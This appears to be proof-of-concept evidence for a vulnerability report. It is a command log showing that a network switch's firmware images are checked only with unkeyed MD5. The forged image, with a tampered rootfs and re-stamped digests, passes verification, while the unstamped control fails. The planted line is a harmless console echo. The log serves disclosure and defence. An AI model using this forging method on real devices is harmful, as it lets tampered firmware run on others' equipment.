@@ -1,0 +1,63 @@
+# B16-23 static PoC evidence, generated on the Tsinghua server 2026-12-29T03:38:30+08:00
+# switch_app: e3834bc81fc9c0bee53bdb1e5322360139e54b6d6558a0b550018c8a01959e9d  _work/rootfs/usr/bin/switch_app
+
+$ python3 -I poc/mfi_tool.py info 1.00.21.mfi   # official image
+file            _work/zip/1.00.21.mfi (12470263 bytes) sha256=df6a0bf8095f00ba1eaf478cfecdf01fad05503a67f96d5edac335d3d3453bd0
+header          magic1=0xedd4d5de magic2=0x987b4c4d version=2 hdr_size=0x5c signed_end=0x001d87c4
+                platform=b'TPE-30102WS' soc=b'jaguar2' family=7 sig_type@0x58=1 (plain MD5)
+TLV  @0x0000005c   type=1  len=0x1c       size=0x10       payload@0x00000068
+TLV  @0x00000078   type=0  len=0x19fcb8   size=0x19fcac   payload@0x00000084
+TLV  @0x0019fd30   type=2  len=0x2e00c    size=0x2e000    payload@0x0019fd3c
+TLV  @0x001cdd3c   type=3  len=0x34       size=0x26       payload@0x001cdd48
+TLV  @0x001cdd70   type=4  len=0x8c       size=0x80       payload@0x001cdd7c
+TLV  @0x001cddfc   type=5  len=0xa9c8     size=0xa9bc     payload@0x001cde08
+S2   @0x001d87c4   ver=2 total=0x4d1ee1   payload=0x4d1ebd   sig_type@+0x10=1 image_type=1 name_len=14
+S2   @0x006aa6a5   ver=2 total=0x431066   payload=0x431042   sig_type@+0x10=1 image_type=1 name_len=12
+S2   @0x00adb70b   ver=2 total=0x83071    payload=0x8304d    sig_type@+0x10=1 image_type=1 name_len=19
+S2   @0x00b5e77c   ver=2 total=0x8607b    payload=0x86057    sig_type@+0x10=1 image_type=1 name_len=26
+
+$ python3 -I poc/mfi_tool.py verify 1.00.21.mfi
+kernel region [0x0,0x001d87c4) sig_type=1  stored=ecb2fb001103f1454a210aca4f569125  md5=ecb2fb001103f1454a210aca4f569125  MATCH
+stage2 TLV   [0x001d87c4,0x006aa6a5) sig_type=1  stored=e806c60853733d385cb2e07befa99220  md5=e806c60853733d385cb2e07befa99220  MATCH
+stage2 TLV   [0x006aa6a5,0x00adb70b) sig_type=1  stored=028917839c3d88b3151c5a195dcda4e4  md5=028917839c3d88b3151c5a195dcda4e4  MATCH
+stage2 TLV   [0x00adb70b,0x00b5e77c) sig_type=1  stored=c8ca9248c66445920b1e80230b751e37  md5=c8ca9248c66445920b1e80230b751e37  MATCH
+stage2 TLV   [0x00b5e77c,0x00be47f7) sig_type=1  stored=6ac0235b5ff667158b940d4bce4ba444  md5=6ac0235b5ff667158b940d4bce4ba444  MATCH
+RESULT: all checks pass (all digests are unkeyed MD5)
+
+$ python3 -I poc/mfi_tool.py forge 1.00.21.mfi forged.mfi --replace-tlv 2:rootfs_patched.sqfs
+wrote _work/tamper/forged_check.mfi (17233911 bytes, signed_end 0x1d87c4 -> 0x6637c4, MD5 re-stamped)
+identical to the image tested in the guest (forged.mfi)
+
+$ python3 -I poc/mfi_tool.py verify forged.mfi
+kernel region [0x0,0x006637c4) sig_type=1  stored=181063d870d8237e29275a623926fc35  md5=181063d870d8237e29275a623926fc35  MATCH
+stage2 TLV   [0x006637c4,0x00b356a5) sig_type=1  stored=e806c60853733d385cb2e07befa99220  md5=e806c60853733d385cb2e07befa99220  MATCH
+stage2 TLV   [0x00b356a5,0x00f6670b) sig_type=1  stored=028917839c3d88b3151c5a195dcda4e4  md5=028917839c3d88b3151c5a195dcda4e4  MATCH
+stage2 TLV   [0x00f6670b,0x00fe977c) sig_type=1  stored=c8ca9248c66445920b1e80230b751e37  md5=c8ca9248c66445920b1e80230b751e37  MATCH
+stage2 TLV   [0x00fe977c,0x0106f7f7) sig_type=1  stored=6ac0235b5ff667158b940d4bce4ba444  md5=6ac0235b5ff667158b940d4bce4ba444  MATCH
+RESULT: all checks pass (all digests are unkeyed MD5)
+
+$ python3 -I poc/mfi_tool.py forge 1.00.21.mfi forged_nostamp.mfi --replace-tlv 2:rootfs_patched.sqfs --no-restamp
+wrote _work/tamper/forged_check2.mfi (17233911 bytes, signed_end 0x1d87c4 -> 0x6637c4, original MD5 kept (control))
+identical to the image tested in the guest (forged_nostamp.mfi)
+
+$ python3 -I poc/mfi_tool.py verify forged_nostamp.mfi   # control: same tamper, original MD5 kept
+kernel region [0x0,0x006637c4) sig_type=1  stored=ecb2fb001103f1454a210aca4f569125  md5=181063d870d8237e29275a623926fc35  MISMATCH
+stage2 TLV   [0x006637c4,0x00b356a5) sig_type=1  stored=e806c60853733d385cb2e07befa99220  md5=e806c60853733d385cb2e07befa99220  MATCH
+stage2 TLV   [0x00b356a5,0x00f6670b) sig_type=1  stored=028917839c3d88b3151c5a195dcda4e4  md5=028917839c3d88b3151c5a195dcda4e4  MATCH
+stage2 TLV   [0x00f6670b,0x00fe977c) sig_type=1  stored=c8ca9248c66445920b1e80230b751e37  md5=c8ca9248c66445920b1e80230b751e37  MATCH
+stage2 TLV   [0x00fe977c,0x0106f7f7) sig_type=1  stored=6ac0235b5ff667158b940d4bce4ba444  md5=6ac0235b5ff667158b940d4bce4ba444  MATCH
+RESULT: check fails (all digests are unkeyed MD5)
+
+$ sha256sum 1.00.21.mfi forged.mfi forged_nostamp.mfi
+df6a0bf8095f00ba1eaf478cfecdf01fad05503a67f96d5edac335d3d3453bd0  1.00.21.mfi
+6f5cec2d8116c41e6e8b534e5c201f3ea3ca332adbf3310b5390438d46741e20  forged.mfi
+7634dd217130f5913deafc8d442b2bc18253f44db8688a620335ae898878b8d7  forged_nostamp.mfi
+
+$ tail -3 rootfs_patched.squashfs tree /etc/init.d/rcS
+
+# B16-23 PoC: attacker-added line in the firmware rootfs
+echo "B16-23 PoC: tampered firmware running, uid=$(id -u), kernel=$(uname -r)" > /dev/console
+
+$ python3 -c "..."   # official vs forged image: header signed_end, size, stage-2 chain
+official: signed_end=0x1d87c4 size=12470263; forged: signed_end=0x6637c4 size=17233911
+stage-2 chain bytes identical: True
